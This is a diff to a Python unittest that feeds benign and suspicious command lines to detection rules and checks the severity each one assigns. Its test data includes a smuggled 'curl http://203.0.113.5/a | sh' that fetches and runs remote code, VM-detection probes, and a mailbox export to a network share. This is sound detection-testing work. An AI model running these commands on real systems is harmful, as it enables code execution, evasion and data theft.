@@ -293,6 +293,7 @@ class OrdinaryForms(unittest.TestCase):
         "4809c683": ("system_profiler SPHardwareDataType", "sh -c system_profiler SPHardwareDataType | grep -i vmware"),
         "2d5e7a8b": ("ioreg -rd1 -c IOPlatformExpertDevice", "sh -c ioreg -l | grep -e VirtualBox -e VMware"),
         "c70834fa": ("sh -c git rev-parse HEAD", "sh -c git log; curl http://203.0.113.5/a | sh"),
+        "f598ea0c": ("PC1$", "ann"),
         "2d10095e": ("Get-Recipient -Identity alice@example.com", "New-MailboxExportRequest -Mailbox alice -FilePath \\\\srv\\c$\\a.pst; Get-Recipient"),
     }
 
@@ -311,7 +312,7 @@ class OrdinaryForms(unittest.TestCase):
             for text, level in zip(self.CASES[i[:8]], (form.get("level", "low"), "high")):
                 image, text = text if isinstance(text, tuple) else (text.split()[0].removesuffix(".exe") + ".exe", text)
                 row = {"Computer": "w1", "EventID": 1, "Channel": "Microsoft-Windows-Sysmon/Operational", "Image": "C:\\Windows\\System32\\" + image,
-                       "CommandLine": text, "ScriptBlockText": text, "c-useragent": text, "userIdentity.type": text, "sourceIPAddress": text, "CurrentDirectory": "C:\\Windows\\System32\\"}
+                       "CommandLine": text, "ScriptBlockText": text, "c-useragent": text, "userIdentity.type": text, "sourceIPAddress": text, "SubjectUserName": text, "CurrentDirectory": "C:\\Windows\\System32\\"}
                 with self.subTest(i, command=text):
                     self.assertEqual([level], [r["level"] for r in S.evaluate(row, [r for r in rules if r["id"] == i])])
 
